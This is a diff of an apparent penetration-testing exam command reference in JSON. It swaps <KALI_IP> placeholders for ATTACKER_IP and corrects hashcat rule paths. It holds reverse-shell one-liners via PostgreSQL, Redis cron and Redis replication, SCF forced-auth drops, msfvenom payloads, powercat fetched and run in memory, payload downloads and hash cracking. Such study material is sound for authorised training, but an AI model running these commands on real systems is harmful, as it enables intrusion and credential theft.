@@ -5163,7 +5163,7 @@
   ],
   "alternatives": [
    {
-    "cmd": "echo -e '[Shell]\\nCommand=2\\nIconFile=\\\\\\\\<KALI_IP>\\\\share\\\\x.ico' > @x.scf && smbclient //$IP/'<SHARE>' -U '<USER>' -c 'put @x.scf'",
+    "cmd": "echo -e '[Shell]\\nCommand=2\\nIconFile=\\\\\\\\ATTACKER_IP\\\\share\\\\x.ico' > @x.scf && smbclient //$IP/'<SHARE>' -U '<USER>' -c 'put @x.scf'",
     "explanation": "Writable share: drop a .scf whose icon is a UNC path to you. Anyone who browses the share authenticates to your listener - forced auth, not poisoning, so it is exam-legal"
    },
    {
@@ -6071,7 +6071,7 @@
   ],
   "alternatives": [
    {
-    "cmd": "psql -h $IP -U '<USER>' -d postgres -c \"COPY (SELECT '') TO PROGRAM 'bash -c \\\"bash -i >& /dev/tcp/'<KALI_IP>'/4444 0>&1\\\"';\"",
+    "cmd": "psql -h $IP -U '<USER>' -d postgres -c \"COPY (SELECT '') TO PROGRAM 'bash -c \\\"bash -i >& /dev/tcp/ATTACKER_IP/4444 0>&1\\\"';\"",
     "explanation": "Straight to a reverse shell, no table needed. Start your listener first"
    },
    {
@@ -6371,11 +6371,11 @@
   ],
   "alternatives": [
    {
-    "cmd": "redis-cli -h $IP config set dir /var/spool/cron && redis-cli -h $IP config set dbfilename root && redis-cli -h $IP set x '\\n* * * * * bash -i >& /dev/tcp/<KALI_IP>/4444 0>&1\\n' && redis-cli -h $IP save",
+    "cmd": "redis-cli -h $IP config set dir /var/spool/cron && redis-cli -h $IP config set dbfilename root && redis-cli -h $IP set x '\\n* * * * * bash -i >& /dev/tcp/ATTACKER_IP/4444 0>&1\\n' && redis-cli -h $IP save",
     "explanation": "Cron write when there is no webroot and no SSH. Needs the redis user to be root, which is common"
    },
    {
-    "cmd": "redis-cli -h $IP slaveof '<KALI_IP>' 6379",
+    "cmd": "redis-cli -h $IP slaveof ATTACKER_IP 6379",
     "explanation": "Replication attack: serve a rogue master, then MODULE LOAD the .so it replicates. Works when every file-write target is unwritable"
    },
    {
@@ -6475,7 +6475,7 @@
     "explanation": "Confirm the credential and see what is deployed. tomcat/tomcat, tomcat/s3cret and admin/admin are the usual pairs"
    },
    {
-    "cmd": "msfvenom -p java/jsp_shell_reverse_tcp LHOST='<KALI_IP>' LPORT='<PORT>' -f war -o rev.war",
+    "cmd": "msfvenom -p java/jsp_shell_reverse_tcp LHOST=ATTACKER_IP LPORT='<PORT>' -f war -o rev.war",
     "explanation": "Build the WAR. The jsp payload runs inside Tomcat itself and needs nothing installed on the target"
    },
    {
@@ -11678,7 +11678,7 @@
   "alternatives": [
    {
     "cmd": "cp /usr/share/powershell-empire/empire/server/data/module_source/management/powercat.ps1 . && python3 -m http.server 8081",
-    "explanation": "Kali's copy of powercat, served from the current directory. Then on the target: powershell -c \"irm http://<KALI_IP>:8081/powercat.ps1 | iex; powercat -c <KALI_IP> -p 443 -e cmd.exe\" - in memory, nothing on disk"
+    "explanation": "Kali's copy of powercat, served from the current directory. Then on the target: powershell -c \"irm http://ATTACKER_IP:8081/powercat.ps1 | iex; powercat -c ATTACKER_IP -p 443 -e cmd.exe\" - in memory, nothing on disk"
    },
    {
     "cmd": "sudo rlwrap nc -lvnp 443",
@@ -11906,7 +11906,7 @@
     "explanation": "Step two: read it. Every hardcoded address, port, path, return address and bad-character list is a line you will change. Published PoCs are sometimes destructive - know what it does before it runs"
    },
    {
-    "cmd": "sed -i \"s/RHOST = .*/RHOST = '$IP'/; s/LHOST = .*/LHOST = '<KALI_IP>'/\" exploit.py",
+    "cmd": "sed -i \"s/RHOST = .*/RHOST = '$IP'/; s/LHOST = .*/LHOST = ATTACKER_IP/\" exploit.py",
     "explanation": "Step three: set target, callback and port. Python 2 syntax means 2to3 or a rewrite of print and urllib before it runs at all"
    },
    {
@@ -11989,7 +11989,7 @@
     "explanation": "Compile for a Linux target. The flags vary per exploit - the comments at the top of the source usually state the exact line"
    },
    {
-    "cmd": "msfvenom -p windows/shell_reverse_tcp LHOST='<KALI_IP>' LPORT=443 EXITFUNC=thread -f c -b \"\\x00\\x0a\\x0d\"",
+    "cmd": "msfvenom -p windows/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 EXITFUNC=thread -f c -b \"\\x00\\x0a\\x0d\"",
     "explanation": "Replace the author's shellcode with yours. EXITFUNC=thread keeps the service alive, and the bad characters are the ones the exploit comments list. Return address must exist on the target's OS"
    },
    {
@@ -15666,91 +15666,18 @@
    },
    {
     "cmd": "",
-    "explanation": "Connect with your Remmina profile (~/evil shared → \\\\tsclient\\evil)",
+    "step": true,
     "section": "ON THE BOX",
-    "route": "RDP",
-    "env": "kali",
-    "step": true
-   },
-   {
-    "cmd": "xfreerdp3 /v:$IP /u:'<USER>' /p:'<PASS>' /cert:ignore /dynamic-resolution /drive:evil,/home/mark/evil",
-    "explanation": "Same session from the command line, ~/evil mapped as \\\\tsclient\\evil",
-    "section": "ON THE BOX",
-    "route": "RDP",
-    "env": "kali",
-    "fallback": true,
-    "useWhen": "Remmina is not set up"
-   },
-   {
-    "cmd": "copy \\\\tsclient\\evil\\winPEASx64.exe C:\\Users\\Public\\wp.exe",
-    "explanation": "On the box: winPEAS from the shared drive",
-    "section": "ON THE BOX",
-    "route": "RDP"
+    "explanation": "No obvious privilege as this user? Enumerate - transfer and run winPEAS / PowerUp / Seatbelt and read the output on its own card, then come back here to spray and Kerberoast.",
+    "links": [
+     [
+      "v3-sa-37",
+      "Run WinPEAS / PowerUp / Seatbelt"
+     ]
+    ]
    }
   ],
   "alternatives": [
-   {
-    "cmd": "certutil -urlcache -f http://<KALI_IP>:8081/winPEASx64.exe C:\\Users\\Public\\wp.exe",
-    "explanation": "Pull it over HTTP instead (python3 -m http.server 8081 in ~/evil)",
-    "section": "ON THE BOX",
-    "route": "RDP",
-    "fallback": true,
-    "useWhen": "\\\\tsclient is empty or drive redirection is blocked - dir \\\\tsclient shows the share name if it isn't evil"
-   },
-   {
-    "cmd": "powershell -c \"iwr http://<KALI_IP>:8081/winPEASx64.exe -OutFile C:\\Users\\Public\\wp.exe\"",
-    "explanation": "The PowerShell form",
-    "section": "ON THE BOX",
-    "route": "RDP",
-    "fallback": true
-   },
-   {
-    "cmd": "certutil -urlcache -f http://<KALI_IP>:8081/winPEASx64.exe C:\\Users\\Public\\wp.exe",
-    "explanation": "winPEAS from ~/evil (python3 -m http.server 8081 on Kali)",
-    "section": "ON THE BOX",
-    "route": [
-     "cmd (rev shell)",
-     "PowerShell (evil-winrm)"
-    ]
-   },
-   {
-    "section": "ON THE BOX",
-    "cmd": "curl http://<KALI_IP>:8081/winPEASx64.exe -o C:\\Users\\Public\\wp.exe",
-    "explanation": "curl.exe ships with Windows 10+. -o, not -OutFile: in cmd, curl is the real curl",
-    "route": [
-     "cmd (rev shell)"
-    ]
-   },
-   {
-    "cmd": "powershell -c \"iwr http://<KALI_IP>:8081/winPEASx64.exe -OutFile C:\\Users\\Public\\wp.exe\"",
-    "explanation": "The PowerShell form",
-    "section": "ON THE BOX",
-    "route": [
-     "cmd (rev shell)"
-    ],
-    "fallback": true,
-    "useWhen": "certutil is blocked or Defender deleted the file"
-   },
-   {
-    "section": "ON THE BOX",
-    "fallback": true,
-    "useWhen": "certutil is blocked or Defender deleted the file",
-    "cmd": "iwr http://<KALI_IP>:8081/winPEASx64.exe -OutFile C:\\Users\\Public\\wp.exe",
-    "explanation": "evil-winrm is PowerShell: iwr natively (curl there is an alias for Invoke-WebRequest, not curl.exe)",
-    "route": [
-     "PowerShell (evil-winrm)"
-    ]
-   },
-   {
-    "cmd": "cmd /c \"if exist C:\\Users\\Public\\wp.exe (echo OK) else (echo MISSING)\"",
-    "explanation": "MISSING = the download failed or Defender ate it. if exist, not dir: as a low-priv user, dir on C:\\Windows\\Temp can say File Not Found for a file that is there.",
-    "section": "ON THE BOX"
-   },
-   {
-    "section": "ON THE BOX",
-    "cmd": "C:\\Users\\Public\\wp.exe quiet",
-    "explanation": "Start winPEAS as the user and read it against the Windows Privilege Escalation tab while the Kali steps below run. Services, scheduled tasks, AlwaysInstallElevated, unquoted paths"
-   },
    {
     "cmd": "nxc_plus -t $ALL_IPS_CSV -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --spray",
     "explanation": "A user with no rights here can be local admin on the next host. Spray the account across the set before escalating anywhere",
@@ -16905,6 +16832,27 @@
     "section": "TRANSFER"
    },
    {
+    "cmd": "cmd /c \"echo hi > C:\\Windows\\Temp\\t.txt & if exist C:\\Windows\\Temp\\t.txt (echo WRITABLE) else (echo NOT WRITABLE)\"",
+    "explanation": "MISSING? First find out whether this user can write to C:\\Windows\\Temp at all (hardened boxes deny it)",
+    "section": "TRANSFER",
+    "fallback": true,
+    "useWhen": "the check says MISSING"
+   },
+   {
+    "cmd": "cmd /c \"certutil -urlcache -f http://ATTACKER_IP:8081/winPEASx64.exe %USERPROFILE%\\Documents\\wp.exe\"",
+    "explanation": "NOT WRITABLE: use your own Documents folder for the download, the run and the output instead (%USERPROFILE% expands inside cmd /c from either shell)",
+    "section": "TRANSFER",
+    "fallback": true,
+    "useWhen": "Temp is NOT WRITABLE"
+   },
+   {
+    "cmd": "cmd /c \"%USERPROFILE%\\Documents\\wp.exe > %USERPROFILE%\\Documents\\wp.txt 2>&1\"",
+    "explanation": "Run from Documents to a file there; read it with type %USERPROFILE%\\Documents\\wp.txt",
+    "section": "TRANSFER",
+    "fallback": true,
+    "useWhen": "Temp is NOT WRITABLE"
+   },
+   {
     "cmd": "start /b C:\\Windows\\Temp\\wp.exe > C:\\Windows\\Temp\\wp.txt 2>&1",
     "explanation": "Run it in the background to a file, the way the mentor sessions do, and keep enumerating by hand while it runs. Watching it scroll is the time sink",
     "section": "RUN",
@@ -16914,12 +16862,12 @@
     ]
    },
    {
-    "cmd": "C:\\Windows\\Temp\\wp.exe > C:\\Windows\\Temp\\wp.txt",
+    "cmd": "cmd /c \"C:\\Windows\\Temp\\wp.exe > C:\\Windows\\Temp\\wp.txt 2>&1\"",
     "section": "RUN",
     "route": [
      "PowerShell (evil-winrm)"
     ],
-    "explanation": "evil-winrm: run it in the foreground to the file (a few minutes). start /b is cmd-only - in PowerShell start is Start-Process and rejects /b"
+    "explanation": "evil-winrm: run it to the file through cmd /c (a few minutes) - PowerShell would otherwise drop the colour escapes and stderr differently. start /b is cmd-only: in PowerShell start is Start-Process and rejects /b"
    },
    {
     "cmd": "C:\\Windows\\Temp\\wp.exe fast > C:\\Windows\\Temp\\wp.txt",
@@ -22416,7 +22364,7 @@
     "explanation": "For a DOMAIN account hash. Using this form with a local account fails as though the hash were wrong, which is the usual confusion on this card"
    },
    {
-    "cmd": "hashcat -m 1000 ~/loot/hashes.txt /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/best66.rule",
+    "cmd": "hashcat -m 1000 ~/loot/hashes.txt /usr/share/wordlists/rockyou.txt -r /usr/share/john/rules/best64.rule",
     "explanation": "Crack the NT hash instead of passing it",
     "note": "A different workflow. Mode 1000 is NTLM. You do not need the plaintext to authenticate - crack only when you need the password itself, for a web login, a service, or reuse outside the domain."
    }
@@ -22701,7 +22649,7 @@
    },
    {
     "set": "review",
-    "when": "Hashes obtained but rockyou exhausted - start the rules lines (best66, rockyou-30000, OneRuleToRuleThemAll) in another terminal, and work another path meanwhile."
+    "when": "Hashes obtained but rockyou exhausted - start the rules lines (best64, rockyou-30000, OneRuleToRuleThemAll) in another terminal, and work another path meanwhile."
    },
    {
     "set": "blocked",
@@ -22756,8 +22704,8 @@
     "env": "kali"
    },
    {
-    "cmd": "hashcat -m 13100 kerberoast.txt /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/best66.rule",
-    "explanation": "Rockyou with best66 - the obvious mutations (Password1!, Summer2024). This Kali ships best66, not best64",
+    "cmd": "hashcat -m 13100 kerberoast.txt /usr/share/wordlists/rockyou.txt -r /usr/share/john/rules/best64.rule",
+    "explanation": "Rockyou with best64 - the obvious mutations (Password1!, Summer2024). On this Kali the file is /usr/share/john/rules/best64.rule",
     "section": "CRACK",
     "env": "kali"
    },
@@ -26566,8 +26514,8 @@
     "explanation": "NTLM (mode 1000) — what you get out of the SAM or impacket-secretsdump. Straight rockyou pass"
    },
    {
-    "cmd": "hashcat -m 1000 ~/loot/hashes.txt /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/best66.rule",
-    "explanation": "Same NTLM hash with a rule file. best66 mutates every candidate, so it costs ~66x the time but catches Password1!, Summer2024 and friends"
+    "cmd": "hashcat -m 1000 ~/loot/hashes.txt /usr/share/wordlists/rockyou.txt -r /usr/share/john/rules/best64.rule",
+    "explanation": "Same NTLM hash with a rule file. best64 mutates every candidate, so it costs ~66x the time but catches Password1!, Summer2024 and friends"
    }
   ],
   "links": [
@@ -26608,7 +26556,7 @@
   "objective": "Pick the hashcat mode that matches the hash in front of you, and decide whether rules are worth the extra time.",
   "env": "kali",
   "expected": "hashcat prints a status block and, on a hit, the hash followed by a colon and the plaintext, then \"Status...: Cracked\". A completed run with no hit says \"Exhausted\". A wrong mode usually gives \"Token length exception\" or \"No hashes loaded\" rather than a silent failure.",
-  "interpretation": "The mode number is the whole game here: hashcat refuses a hash that does not fit the mode's shape, so \"Token length exception\" means you chose the wrong -m or your hash file has extra text in it (a header, a username column, a colour escape from a pipe). The dangerous case is the one where the shape fits but the algorithm is wrong — a 32-hex string is valid for both MD5 (0) and NTLM (1000), so context decides: out of a SAM dump or secretsdump it is NTLM, out of a web database it is MD5. Note that mode 1000 (NTLM) and mode 5600 (NetNTLMv2) are different things that are easy to confuse: 1000 is the stored account hash you can also pass with pass-the-hash, 5600 is a network authentication capture that is only useful cracked or relayed. Some hashes are not worth attacking at all. A machine account hash (the account name ends in $) is a long random machine-generated password — it will not crack, so pass it or use it for Kerberos instead. Rules are the single biggest win on human-chosen passwords, but they multiply runtime, so apply them to NTLM and skip them on bcrypt. \"Exhausted\" is a real result: rockyou plus best66 failing usually means the password is not in the wordlist, and the intended path is pass-the-hash or another credential, not a bigger wordlist.",
+  "interpretation": "The mode number is the whole game here: hashcat refuses a hash that does not fit the mode's shape, so \"Token length exception\" means you chose the wrong -m or your hash file has extra text in it (a header, a username column, a colour escape from a pipe). The dangerous case is the one where the shape fits but the algorithm is wrong — a 32-hex string is valid for both MD5 (0) and NTLM (1000), so context decides: out of a SAM dump or secretsdump it is NTLM, out of a web database it is MD5. Note that mode 1000 (NTLM) and mode 5600 (NetNTLMv2) are different things that are easy to confuse: 1000 is the stored account hash you can also pass with pass-the-hash, 5600 is a network authentication capture that is only useful cracked or relayed. Some hashes are not worth attacking at all. A machine account hash (the account name ends in $) is a long random machine-generated password — it will not crack, so pass it or use it for Kerberos instead. Rules are the single biggest win on human-chosen passwords, but they multiply runtime, so apply them to NTLM and skip them on bcrypt. \"Exhausted\" is a real result: rockyou plus best64 failing usually means the password is not in the wordlist, and the intended path is pass-the-hash or another credential, not a bigger wordlist.",
   "alternatives": [
    {
     "cmd": "hashcat -m 0 hashes.txt /usr/share/wordlists/rockyou.txt",
@@ -26657,7 +26605,7 @@
     "explanation": "Scrape the target web site for candidate words, including ones with digits in them. Depth 3, minimum length 5"
    },
    {
-    "cmd": "hashcat -m 1000 hashes.txt custom-words.txt -r /usr/share/hashcat/rules/best66.rule -r /usr/share/hashcat/rules/toggles1.rule",
+    "cmd": "hashcat -m 1000 hashes.txt custom-words.txt -r /usr/share/john/rules/best64.rule -r /usr/share/hashcat/rules/toggles1.rule",
     "explanation": "Crack with the scraped list and two stacked rule files. A few hundred relevant words plus heavy mutation beats rockyou on a company-flavoured password"
    },
    {
@@ -26743,7 +26691,7 @@
    },
    {
     "cmd": "hashid2 -c '<HASH>'",
-    "explanation": "Identify and crack in one shot (rockyou plus best66 rules). Prints the plaintext, or tells you to pass the hash instead. It writes the hash file itself so there is nothing to fumble"
+    "explanation": "Identify and crack in one shot (rockyou plus best64 rules). Prints the plaintext, or tells you to pass the hash instead. It writes the hash file itself so there is nothing to fumble"
    }
   ],
   "links": [
@@ -26781,7 +26729,7 @@
    }
   ],
   "expected": "hashid2 prints the identified type, the hashcat mode and a suggested command; with -c it either prints the recovered plaintext or states that it was not cracked. hashcat --identify prints a list of candidate modes. The shape itself is the result: $6$... is sha512crypt, 32 hex is NTLM or MD5, user::DOMAIN:<challenge>:<blob> is NetNTLMv2, $krb5tgs$ / $krb5asrep$ are Kerberos.",
-  "interpretation": "The decision this card exists for is not \"which mode\" but \"crack, pass, or leave it\". An NT hash can be used directly with pass-the-hash, so cracking it is optional and often a waste of exam time. A machine account hash (account name ending in $) is a random machine-generated password and will not crack — treat identifying one as a completed check with a negative cracking answer. Domain cached credentials (DCC2/mscash2) are deliberately slow and at any realistic scale will not finish inside the exam, so note them and move on. bcrypt is the same story in a web context. The ambiguity that actually bites is 32 hex characters: MD5 and NTLM are indistinguishable by shape, so let the source decide — SAM or secretsdump means NTLM, a web application table means MD5. The other recurring self-inflicted failure is documented in this task's own note: hashid2 prints formatted, coloured text, so redirecting it into a hash file produces a file hashcat rejects with \"Token length exception\". Use -c when you want it to write the hash file itself.\n\nWork out the cost before you start. Keyspace is charset to the power of length; divide by the rate hashcat -b reports on your own hardware and you have the time estimate. A crack that will take a week is a decision, not a background task - note the hash and move on. For formats hashcat does not handle, John takes custom rules in /etc/john/john.conf under a [List.Rules:name] header, used with --rules=name.\n\nOne thing to check before the exam rather than during it: the rule every guide names, best64, is not in hashcat’s rules directory on this build - hashcat ships best66, and best64 sits under /usr/share/john/rules. Either works, but a command that names a file that is not there fails in a way that reads like the hash being wrong.\n\nKeePass databases are worth the detour: keepass2john turns a .kdbx into a hash, hashcat -m 13400 cracks it against rockyou more often than you would expect, and the contents are usually credentials for everything else on the network. kpcli reads the database afterwards but is not installed here - the KeePassXC GUI or a Python reader does the same job.",
+  "interpretation": "The decision this card exists for is not \"which mode\" but \"crack, pass, or leave it\". An NT hash can be used directly with pass-the-hash, so cracking it is optional and often a waste of exam time. A machine account hash (account name ending in $) is a random machine-generated password and will not crack — treat identifying one as a completed check with a negative cracking answer. Domain cached credentials (DCC2/mscash2) are deliberately slow and at any realistic scale will not finish inside the exam, so note them and move on. bcrypt is the same story in a web context. The ambiguity that actually bites is 32 hex characters: MD5 and NTLM are indistinguishable by shape, so let the source decide — SAM or secretsdump means NTLM, a web application table means MD5. The other recurring self-inflicted failure is documented in this task's own note: hashid2 prints formatted, coloured text, so redirecting it into a hash file produces a file hashcat rejects with \"Token length exception\". Use -c when you want it to write the hash file itself.\n\nWork out the cost before you start. Keyspace is charset to the power of length; divide by the rate hashcat -b reports on your own hardware and you have the time estimate. A crack that will take a week is a decision, not a background task - note the hash and move on. For formats hashcat does not handle, John takes custom rules in /etc/john/john.conf under a [List.Rules:name] header, used with --rules=name.\n\nOne thing to check before the exam rather than during it: best64.rule is not in hashcat's own rules directory on this build - it sits under /usr/share/john/rules, and the cards use that path. A command that names a file that is not there fails in a way that reads like the hash being wrong.\n\nKeePass databases are worth the detour: keepass2john turns a .kdbx into a hash, hashcat -m 13400 cracks it against rockyou more often than you would expect, and the contents are usually credentials for everything else on the network. kpcli reads the database afterwards but is not installed here - the KeePassXC GUI or a Python reader does the same job.",
   "decision": [
    {
     "set": "done_find",
@@ -26814,8 +26762,8 @@
     "explanation": "See what a rule actually produces before spending hours on it. Rules on one line apply together; on separate lines they are separate candidates"
    },
    {
-    "cmd": "ls /usr/share/hashcat/rules/ && hashcat -m <MODE> hashes.txt /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/best66.rule --force",
-    "explanation": "best66 first - note this Kali ships best66, not the best64 every guide names, and best64 is under /usr/share/john/rules. Match the rule set to the password policy you found"
+    "cmd": "ls /usr/share/hashcat/rules/ && hashcat -m <MODE> hashes.txt /usr/share/wordlists/rockyou.txt -r /usr/share/john/rules/best64.rule --force",
+    "explanation": "best64 first - on this Kali it lives under /usr/share/john/rules, not in hashcat's own rules folder. Match the rule set to the password policy you found"
    },
    {
     "cmd": "hash-identifier",
@@ -26962,7 +26910,7 @@
     "note": "NetNTLMv1 is rare on anything current. If you have it, it is because the host was configured to accept the downgrade."
    },
    {
-    "cmd": "hashcat -m 1000 hash.txt wordlist.txt -r /usr/share/hashcat/rules/best66.rule -r /usr/share/hashcat/rules/toggles1.rule",
+    "cmd": "hashcat -m 1000 hash.txt wordlist.txt -r /usr/share/john/rules/best64.rule -r /usr/share/hashcat/rules/toggles1.rule",
     "explanation": "Stacked rules on an NTLM hash — two rule files, so the candidate count is the product of both",
     "note": "Stacking is for the fast modes. On a Kerberos or NetNTLMv2 hash it is far slower per candidate than on raw NTLM."
    }
@@ -26980,15 +26928,15 @@
     "explanation": "Step 1: straight rockyou. Cheap, fast on the fast modes, and it is what the majority of deliberately weak passwords are drawn from"
    },
    {
-    "cmd": "hashcat -m <MODE> hash.txt /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/best66.rule",
-    "explanation": "Step 2: rockyou plus best66, which covers the obvious mutations (Password1!, p@ssw0rd, Summer2024)"
+    "cmd": "hashcat -m <MODE> hash.txt /usr/share/wordlists/rockyou.txt -r /usr/share/john/rules/best64.rule",
+    "explanation": "Step 2: rockyou plus best64, which covers the obvious mutations (Password1!, p@ssw0rd, Summer2024)"
    },
    {
     "cmd": "cewl http://$IP -d 3 -m 5 --with-numbers -w cewl-words.txt",
     "explanation": "Step 3: build a wordlist out of the target's own web site — company, product and place names rockyou has never heard of"
    },
    {
-    "cmd": "hashcat -m <MODE> hash.txt cewl-words.txt -r /usr/share/hashcat/rules/best66.rule",
+    "cmd": "hashcat -m <MODE> hash.txt cewl-words.txt -r /usr/share/john/rules/best64.rule",
     "explanation": "Step 4: the custom list with rules, which is what catches CompanyName2024!"
    }
   ],
@@ -28421,7 +28369,7 @@
     "explanation": "Database first: without it hosts, services and creds do not persist, and the workspace keeps one exam separate from your practice"
    },
    {
-    "cmd": "msfconsole -q -x \"use multi/handler; set payload windows/x64/shell_reverse_tcp; set LHOST <KALI_IP>; set LPORT 443; set ExitOnSession false; run -j\"",
+    "cmd": "msfconsole -q -x \"use multi/handler; set payload windows/x64/shell_reverse_tcp; set LHOST ATTACKER_IP; set LPORT 443; set ExitOnSession false; run -j\"",
     "explanation": "ExitOnSession false plus run -j keeps the handler alive for a second shell. multi/handler is allowed on every target"
    },
    {
@@ -29517,7 +29465,7 @@
     "explanation": "Net-NTLMv2 from a captured auth"
    },
    {
-    "cmd": "hashcat -m 1000 ntlm.txt /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/best66.rule",
+    "cmd": "hashcat -m 1000 ntlm.txt /usr/share/wordlists/rockyou.txt -r /usr/share/john/rules/best64.rule",
     "explanation": "The rules pass when the plain list fails"
    }
   ],
@@ -29599,8 +29547,8 @@
   ],
   "alternatives": [
    {
-    "cmd": "upload winPEASx64.exe C:/Windows/Temp/wp.exe",
-    "explanation": "Inside the session: upload"
+    "cmd": "upload '<FILE>' C:/Windows/Temp/'<FILE>'",
+    "explanation": "Inside the session: upload a file from the directory you started evil-winrm in (forward slashes in the remote path). The WinPEAS card has the real lines"
    },
    {
     "cmd": "download C:/Windows/Temp/sam.bak ./sam.bak",
@@ -29692,33 +29640,33 @@
   "manual": "MsfVenom - a Metasploit standalone payload generator.\nAlso a replacement for msfpayload and msfencode.\nUsage: /usr/bin/msfvenom [options] <var=val>\nExample: /usr/bin/msfvenom -p windows/meterpreter/reverse_tcp LHOST=<IP> -f exe -o payload.exe\n\nOptions:\n    -l, --list            <type>     List all modules for [type]. Types are: payloads, encoders, nops, platforms, archs, encrypt, formats, all\n    -p, --payload         <payload>  Payload to use (--list payloads to list, --list-options for arguments). Specify '-' or STDIN for custom\n        --list-options               List --payload <value>'s standard, advanced and evasion options\n    -f, --format          <format>   Output format (use --list formats to list)\n    -e, --encoder         <encoder>  The encoder to use (use --list encoders to list)\n        --service-name    <value>    The service name to use when generating a service binary\n        --sec-name        <value>    The new section name to use when generating large Windows binaries. Default: random 4-character alpha string\n        --smallest                   Generate the smallest possible payload using all available encoders\n        --encrypt         <value>    The type of encryption or encoding to apply to the shellcode (use --list encrypt to list)\n        --encrypt-key     <value>    A key to be used for --encrypt\n        --encrypt-iv      <value>    An initialization vector for --encrypt\n    -a, --arch            <arch>     The architecture to use for --payload and --encoders (use --list archs to list)\n        --platform        <platform> The platform for --payload (use --list platforms to list)\n    -o, --out             <path>     Save the payload to a file\n    -b, --bad-chars       <list>     Characters to avoid example: '\\x00\\xff'\n    -n, --nopsled         <length>   Prepend a nopsled of [length] size on to the payload\n        --pad-nops                   Use nopsled size specified by -n <length> as the total payload size, auto-prepending a nopsled of quantity (nops minus payload length)\n    -s, --space           <length>   The maximum size of the resulting payload\n        --encoder-space   <length>   The maximum size of the encoded payload (defaults to the -s value)\n    -i, --iterations      <count>    The number of times to encode the payload\n    -c, --add-code        <path>     Specify an additional win32 shellcode file to include\n    -x, --template        <path>     Specify a custom executable file to use as a template\n    -k, --keep                       Preserve the --template behaviour and inject the payload as a new thread\n    -v, --var-name        <value>    Specify a custom variable name to use for certain output formats\n    -t, --timeout         <second>   The number of seconds to wait when reading the payload from STDIN (default 30, 0 to disable)\n        --refresh-cache              Rebuild the module metadata cache from disk before listing\n    -h, --help                       Show this message",
   "commands": [
    {
-    "cmd": "msfvenom -p windows/x64/shell_reverse_tcp LHOST='<KALI_IP>' LPORT=443 -f exe -o rev.exe",
+    "cmd": "msfvenom -p windows/x64/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f exe -o rev.exe",
     "explanation": "Windows reverse shell exe"
    },
    {
-    "cmd": "msfvenom -p linux/x64/shell_reverse_tcp LHOST='<KALI_IP>' LPORT=443 -f elf -o rev.elf",
+    "cmd": "msfvenom -p linux/x64/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f elf -o rev.elf",
     "explanation": "Linux reverse shell"
    },
    {
-    "cmd": "msfvenom -p java/jsp_shell_reverse_tcp LHOST='<KALI_IP>' LPORT=443 -f war -o rev.war",
+    "cmd": "msfvenom -p java/jsp_shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f war -o rev.war",
     "explanation": "Tomcat WAR"
    },
    {
-    "cmd": "msfvenom -p windows/shell_reverse_tcp LHOST='<KALI_IP>' LPORT=443 EXITFUNC=thread -f c -b '\\x00\\x0a\\x0d'",
+    "cmd": "msfvenom -p windows/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 EXITFUNC=thread -f c -b '\\x00\\x0a\\x0d'",
     "explanation": "Shellcode for a public exploit, bad chars excluded"
    }
   ],
   "alternatives": [
    {
-    "cmd": "msfvenom -p windows/x64/shell_reverse_tcp LHOST='<KALI_IP>' LPORT=443 -f dll -o rev.dll",
+    "cmd": "msfvenom -p windows/x64/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f dll -o rev.dll",
     "explanation": "A DLL for hijacking"
    },
    {
-    "cmd": "msfvenom -p windows/x64/shell_reverse_tcp LHOST='<KALI_IP>' LPORT=443 -f msi -o rev.msi",
+    "cmd": "msfvenom -p windows/x64/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f msi -o rev.msi",
     "explanation": "An MSI for AlwaysInstallElevated"
    },
    {
-    "cmd": "msfvenom -p windows/x64/shell_reverse_tcp LHOST='<KALI_IP>' LPORT=443 -f aspx -o rev.aspx",
+    "cmd": "msfvenom -p windows/x64/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f aspx -o rev.aspx",
     "explanation": "IIS upload"
    },
    {
@@ -29964,7 +29912,7 @@
     "explanation": "The proxy on Kali; then in it: session, start"
    },
    {
-    "cmd": "ligolo-agent -connect '<KALI_IP>':11601 -ignore-cert",
+    "cmd": "ligolo-agent -connect ATTACKER_IP:11601 -ignore-cert",
     "explanation": "On the foothold (agent.exe on Windows). Then in the proxy: session, start"
    },
    {
